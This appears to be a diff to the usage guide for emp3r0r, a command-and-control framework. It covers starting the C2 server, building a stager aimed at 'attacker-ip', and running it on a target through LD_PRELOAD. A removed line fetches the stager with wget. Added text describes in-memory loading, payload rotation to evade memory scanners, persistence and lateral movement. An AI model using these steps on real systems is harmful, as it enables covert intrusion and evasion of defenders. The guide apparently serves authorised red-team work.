@@ -4,20 +4,21 @@ This guide outlines the typical workflow for using emp3r0r, from setting up the 
 
 ## 1. Start the C2 Server
 
-The C2 server is the central hub for managing agents.
+The C2 server is the central hub. Initialize it with your host details and operators.
 
 ```bash
 # Start the C2 server
 emp3r0r server --c2-hosts 'your.domain.com' --port 12345 --operators 2
 ```
 
-Then, in a new terminal window (or tmux pane), start the client console:
+Then, connect as an operator:
 
 ```bash
 emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.com
 ```
 
-This will launch the console interface.
+> [!NOTE]
+> Before moving to agent generation, consider customizing your transport paths in the `Customizable Transport` section of the console or during `generate`.
 
 ## 2. Generate an Agent (with Conditional C2)
 
@@ -115,30 +116,31 @@ set passphrase my_secret_key
 run
 ```
 
-## 4. Set up a Stager (recommended for stealth)
+## 4. Recommended Stealth Deployment: shellcode_stager
 
-Use the stager to keep the full agent encrypted at rest and only decrypt in memory on the target.
+For Linux targets, the **`shellcode_stager`** via memory execution is the gold standard for stealth.
 
-1. **Host the encrypted payload**: From the console, run `use stager`, set `DOWNLOAD_HOST`, `DOWNLOAD_PORT`, `DOWNLOAD_PATH`, `DOWNLOAD_KEY`, choose `BUILD_EXE`/`ARCH`, then `run` to build the stager and place the encrypted payload on the emp3r0r listener (you can put a reverse proxy in front of it).
-2. **Serve the payload**: Serve it via the emp3r0r listener (optionally behind a reverse proxy); the stager cannot download from arbitrary servers. The listener type must match the stager's configuration (HTTP, TCP, or UDP).
-3. **Deploy stager to target**: Drop `stager.so` (preferred) or the executable to the target.
-4. **Execute**: For `.so`, load via `LD_PRELOAD=./stager.so <benign_cmd>`; for exe, run it directly. The stager fetches, decrypts, and runs the agent in memory, then obeys the conditional C2 indicator before contacting C2.
+1.  **Preparation**: In the console, configure the `shellcode_stager`:
+    ```bash
+    use shellcode_stager
+    set DOWNLOAD_HOST attacker-ip
+    set DOWNLOAD_PORT 8080
+    run
+    ```
+2.  **Listener Setup**: Ensure a matching standalone listener is running (e.g., `emp3r0r-listener --type http --port 8080`).
+3.  **Deployment**: Transfer the stager (executable or `.so`) to the target.
+    - **Executable**: Run directly: `./stager`
+    - **Shared Object**: Load via `LD_PRELOAD=./stager.so ls`
+4.  **How it works**:
+    - The stager pulls the encrypted agent from your listener.
+    - It decrypts and loads the agent **directly into shared memory**.
+    - The stager manages the agent's lifecycle, supporting **self-suspension** and **XOR-based payload rotation** while idle to evade memory scanners.
 
-## 5. Deploy to Target
+## 5. Execution and Connectivity
 
-Transfer the agent (or stager) to the target machine. You can use `scp`, `curl`, `wget`, or any other method.
+The agent will now check your **Conditional C2 indicator** (if configured). It will not contact the C2 server until the indicator is live and the randomized wait window has passed.
 
-### Execution
-
-- **Stager path (recommended)**
-
-```bash
-# On target
-wget http://attacker-ip:8000/stager.so
-LD_PRELOAD=./stager.so ls   # or run stager executable directly
-```
-
-The stager pulls the encrypted agent, decrypts in memory, and the agent waits on your indicator before dialing C2.
+Once connected, you'll see a notification in the `emp3r0r` console.
 
 - **Standalone agent**
 
@@ -200,10 +202,9 @@ set <option> <value>
 run
 ```
 
-### Common Tasks
-
-- **File Management**: Use `ls`, `cd`, `cp`, `mv`, `rm`, `get`, `put` commands directly in the console.
-- **Shell Access**: Use the `interactive_shell` module for a fully interactive shell.
+- **In-Memory Helpers**:
+    - Use `sysinfo` for a rapid system overview.
+    - Use the `mem://` prefix for memory-backed, encrypted file operations (e.g., `put local_file mem://secret`).
+- **Lateral Movement**: Use the `listener` module to serve stagers/payloads internally.
 - **Persistence**: Use the `get_persistence` module.
-- **Privilege Escalation**: Use the `lpe_suggest` module.
-- **Lateral Movement**: Use the `listener` module to serve payloads internally (see section 3).
+- **BOF Modules**: Stealthily execute small, specialized tasks using **Linux/Windows BOFs**.
